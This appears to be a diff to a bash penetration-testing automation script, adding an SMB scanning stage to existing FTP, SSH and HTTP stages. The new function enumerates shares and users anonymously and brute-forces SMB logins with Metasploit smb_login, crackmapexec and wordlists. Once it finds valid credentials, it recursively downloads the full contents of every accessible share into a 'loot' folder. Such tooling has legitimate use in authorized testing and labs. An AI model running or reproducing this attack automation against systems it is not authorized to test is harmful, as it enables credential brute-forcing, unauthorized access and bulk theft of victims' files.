@@ -204,7 +204,7 @@ ftp_scan()
   loot_dir="$FOLDER_ROOT/loot/ftp"
 
   # Check if FTP anonymous login is available
-  ftp_anon_output=$(xmllint --xpath '//script[@id="ftp-anon"]/@output' "$FOLDER_ROOT/scans/nmap/script_${port}.xml" 2>/dev/null)
+  ftp_anon_output=$(xmllint --xpath '//script[@id="ftp-anon"]/@output' "$FOLDER_ROOT/scans/nmap/script_${port}.xml" 2>/dev/null || true)
 
   if [[ $ftp_anon_output == *"Anonymous FTP login allowed"* ]]; then
     echo -e "${GREEN}[*]${NC} FTP Anonymous login is available."
@@ -420,6 +420,242 @@ scan_http()
   done <<< "$ports"
 }
 
+scan_smb()
+{
+  # Target IP
+  local target="${1:-}"
+  # XML with services from previous scans result
+  local services_xml="$FOLDER_ROOT/scans/nmap/services_scan.xml"
+  # Port, loot dir, outputs
+  local port loot_dir anon_output readable_shares users_file dict
+  local user pass found_creds=""
+
+  # Get SMB port from the service scan (prefer 445)
+  port=$(xmllint --xpath '//port[state/@state="open"][service/@name="microsoft-ds" or service/@name="netbios-ssn"]/@portid' "$services_xml" 2>/dev/null \
+          | grep -oP '\d+' | sort -un || true)
+
+  if [[ -z $port ]]; then
+    echo -e "${RED}[*]${NC} No SMB service detected."
+    return 0
+  fi
+
+  grep -qx 445 <<< "$port" && port=445 || port=$(head -1 <<< "$port")
+
+  loot_dir="$FOLDER_ROOT/loot/smb"
+  mkdir -p "$loot_dir"
+
+  # --- Anonymous enumeration (always runs) --- #
+  echo -e "${CYAN}[*]${NC} ${PURPLE}Enumerating SMB as anonymous...${NC}"
+
+  anon_output=$(crackmapexec smb "$target" -u "" -p "" --shares 2>&1)
+  echo "$anon_output" > "$loot_dir/cme_anon_shares.txt"
+  echo "$anon_output" | sed "s/^/ ${CYAN}│ ${NC}/"
+
+  echo -e "${CYAN}[*]${NC} Launching enum4linux -a..."
+  enum4linux -a "$target" > "$loot_dir/enum4linux.txt" 2>&1
+  echo -e "${GREEN}[*]${NC} enum4linux output saved to $loot_dir/enum4linux.txt"
+
+  readable_shares=$(echo "$anon_output" | grep -oP '^\S+\s+\K[\w$]+(?=\s+READ)' || true)
+
+  if [[ -n $readable_shares ]]; then
+    echo -e "${GREEN}[+]${NC} Shares accessible anonymously:"
+    while IFS= read -r share; do
+      [[ -z $share ]] && continue
+      echo -e "${CYAN} ├─ ${NC}${ORANGE}$share${NC}"
+      smbclient -N "//$target/$share" -c 'recurse ON; prompt OFF; ls' \
+        > "$loot_dir/anon_${share}_listing.txt" 2>&1
+    done <<< "$readable_shares"
+    echo -e "${CYAN}[*]${NC} Listings saved to ${loot_dir}/anon_<share>_listing.txt"
+  else
+    echo -e "${RED}[*]${NC} No shares accessible anonymously."
+  fi
+
+  # --- User enumeration via Metasploit (always runs) --- #
+  echo -e "${CYAN}[*]${NC} ${PURPLE}Enumerating users with smb_enumusers...${NC}"
+  users_file="$loot_dir/users.txt"
+
+  msfconsole -q -x "
+    use auxiliary/scanner/smb/smb_enumusers;
+    set RHOSTS $target;
+    set RPORT $port;
+    run;
+    exit" > "$loot_dir/smb_enumusers.txt" 2>&1
+
+  grep -oP 'Users found: \K.*' "$loot_dir/smb_enumusers.txt" \
+    | tr -d '[]' | tr ',' '\n' | sed 's/^ *//;s/ *$//' | grep -v '^$' > "$users_file" || true
+
+  if [[ -s $users_file ]]; then
+    echo -e "${GREEN}[+]${NC} Users enumerated:"
+    sed "s/^/ ${CYAN}│ ${NC}/" "$users_file"
+  else
+    echo -e "${RED}[*]${NC} No users were enumerated."
+  fi
+
+  # --- Bruteforce block (mirrors ftp_scan/ssh_scan structure) --- #
+  if (( BRUTE_FORCE )); then
+    echo -e "${CYAN}[*]${NC} Bruteforce mode was selected."
+
+    # Share name bruteforce
+    echo -e "${CYAN}[*]${NC} ${PURPLE}Fuzzing share names...${NC}"
+
+    dict="${SHARE_WORDLIST:-/usr/share/seclists/Discovery/SMB/share-names.txt}"
+    if [[ ! -f $dict ]]; then
+      echo -e "${YELLOW}[*]${NC} Wordlist $dict not found, using a basic list."
+      dict="/tmp/smb_common_shares.txt"
+      printf '%s\n' ADMIN\$ C\$ IPC\$ print\$ users home shared backup data public www web files docs tmp software > "$dict"
+    fi
+
+    while read -r s; do
+      [[ -z $s ]] && continue
+      out=$(smbclient -N "//$target/$s" -c 'ls' 2>&1)
+      if echo "$out" | grep -q 'NT_STATUS_BAD_NETWORK_NAME'; then
+        echo -e "${RED}[-]${NC} $s"
+      else
+        echo -e "${GREEN}[+]${NC} $s"
+      fi
+    done < "$dict"
+
+    # Credential bruteforce
+    if [[ -z $CREDS ]]; then
+      echo -e "${CYAN}[*]${NC} Initiating bruteforce without credentials."
+
+      local user_wordlists=(
+        "$users_file"
+        /usr/share/metasploit-framework/data/wordlists/unix_users.txt
+        /usr/share/metasploit-framework/data/wordlists/common_users.txt
+      )
+
+      for ul in "${user_wordlists[@]}"; do
+        [[ -s $ul ]] || continue
+        [[ -n $found_creds ]] && break
+        echo -e "${CYAN}[*]${NC} Trying user wordlist: ${ORANGE}$ul${NC}"
+
+        out=$(msfconsole -q -x "
+          use auxiliary/scanner/smb/smb_login;
+          set RHOSTS $target;
+          set RPORT $port;
+          set USER_FILE $ul;
+          set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt;
+          set STOP_ON_SUCCESS true;
+          set CreateSession true;
+          run;
+          exit" 2>&1)
+
+        echo "$out" >> "$loot_dir/smb_login.txt"
+
+        if echo "$out" | grep -q 'Success:'; then
+          found_creds=$(echo "$out" | grep -oP "Success: '\K[^']*(?=')" | head -1)
+          echo -e "${GREEN}[+]${NC} Valid SMB credentials found: $found_creds"
+        fi
+      done
+
+      [[ -z $found_creds ]] && echo -e "${RED}[*]${NC} No valid credentials found."
+
+    elif [[ $CREDS != *:* ]]; then
+      user=$CREDS
+      echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
+      echo "$user" > "$loot_dir/single_user.txt"
+
+      out=$(msfconsole -q -x "
+        use auxiliary/scanner/smb/smb_login;
+        set RHOSTS $target;
+        set RPORT $port;
+        set USER_FILE $loot_dir/single_user.txt;
+        set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt;
+        set STOP_ON_SUCCESS true;
+        set CreateSession true;
+        run;
+        exit" 2>&1)
+
+      echo "$out" > "$loot_dir/smb_login.txt"
+
+      if echo "$out" | grep -q 'Success:'; then
+        found_creds=$(echo "$out" | grep -oP "Success: '\K[^']*(?=')" | head -1)
+        echo -e "${GREEN}[+]${NC} Valid SMB credentials found: $found_creds"
+      fi
+
+    else
+      user=${CREDS%%:*}
+      pass=${CREDS#*:}
+
+      if [[ -z $user && -z $pass ]]; then
+        echo -e "${RED}[-]${NC} --creds is empty on both sides of ':'" >&2
+        return 1
+      elif [[ -z $user ]]; then
+        echo -e "${YELLOW}[*]${NC} Password known, cracking username..." >&2
+        out=$(crackmapexec smb "$target" -u "$users_file" -p "$pass" 2>&1)
+        echo "$out" > "$loot_dir/cme_pass_bruteforce.txt"
+        if [[ $out == *"[+]"* ]]; then
+          user=$(echo "$out" | grep -oP '\[\+\]\s+\S+\s+\K\S+(?=:)' | head -1)
+          found_creds="$user:$pass"
+          echo -e "${GREEN}[+]${NC} Username found: $found_creds"
+        fi
+      elif [[ -z $pass ]]; then
+        echo -e "${YELLOW}[*]${NC} Username known ($user), cracking password..." >&2
+        echo "$user" > "$loot_dir/single_user.txt"
+
+        out=$(msfconsole -q -x "
+          use auxiliary/scanner/smb/smb_login;
+          set RHOSTS $target;
+          set RPORT $port;
+          set USER_FILE $loot_dir/single_user.txt;
+          set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt;
+          set STOP_ON_SUCCESS true;
+          set CreateSession true;
+          run;
+          exit" 2>&1)
+
+        echo "$out" > "$loot_dir/smb_login.txt"
+
+        if echo "$out" | grep -q 'Success:'; then
+          found_creds=$(echo "$out" | grep -oP "Success: '\K[^']*(?=')" | head -1)
+          echo -e "${GREEN}[+]${NC} Valid SMB credentials found: $found_creds"
+        fi
+      else
+        echo -e "${GREEN}[*]${NC} Full credentials: $user:$pass" >&2
+        out=$(crackmapexec smb "$target" -u "$user" -p "$pass" 2>&1)
+        if [[ $out == *"[+]"* ]]; then
+          echo -e "${GREEN}[*]${NC} Valid SMB credentials found: $user:$pass"
+          found_creds="$user:$pass"
+        else
+          echo -e "${RED}[*]${NC} Invalid credentials: $user:$pass"
+        fi
+      fi
+    fi
+
+    # --- Authenticated enumeration with smbmap (only reached via bruteforce) --- #
+    if [[ -n $found_creds ]]; then
+      user=${found_creds%%:*}
+      pass=${found_creds#*:}
+
+      echo -e "${CYAN}[*]${NC} ${PURPLE}Enumerating shares with smbmap using $user:$pass...${NC}"
+      smbmap -u "$user" -p "$pass" -H "$target" | tee "$loot_dir/smbmap_shares.txt"
+
+      local accessible_shares
+      accessible_shares=$(grep -oP '^\s*\K[\w$]+(?=\s+(READ|WRITE))' "$loot_dir/smbmap_shares.txt" || true)
+
+      if [[ -n $accessible_shares ]]; then
+        while IFS= read -r share; do
+          [[ -z $share ]] && continue
+          echo -e "${CYAN} ├─ ${NC}${ORANGE}$share${NC}: recursive listing"
+          smbmap -u "$user" -p "$pass" -H "$target" -R "$share" \
+            > "$loot_dir/smbmap_${share}_recursive.txt" 2>&1
+
+          echo -e "${CYAN} ├─ ${NC}${ORANGE}$share${NC}: downloading full content"
+          mkdir -p "$loot_dir/dump_${share}"
+          (cd "$loot_dir/dump_${share}" && smbmap -u "$user" -p "$pass" -H "$target" -R "$share" --download "${share}/*")
+        done <<< "$accessible_shares"
+      else
+        echo -e "${RED}[*]${NC} No readable/writable shares found with smbmap."
+      fi
+    else
+      echo -e "${RED}[*]${NC} No credentials available, skipping smbmap enumeration."
+    fi
+  fi
+
+  echo -e "${GREEN}[*]${NC} SMB scan completed."
+}
+
 # --- Help --- #
 
 tool_help()
@@ -490,6 +726,7 @@ scan_target()
   ftp_scan "$TARGET"
   ssh_scan "$TARGET"
   scan_http "$TARGET"
+  scan_smb "$TARGET"
 
   (( VERBOSE )) && set +x
 
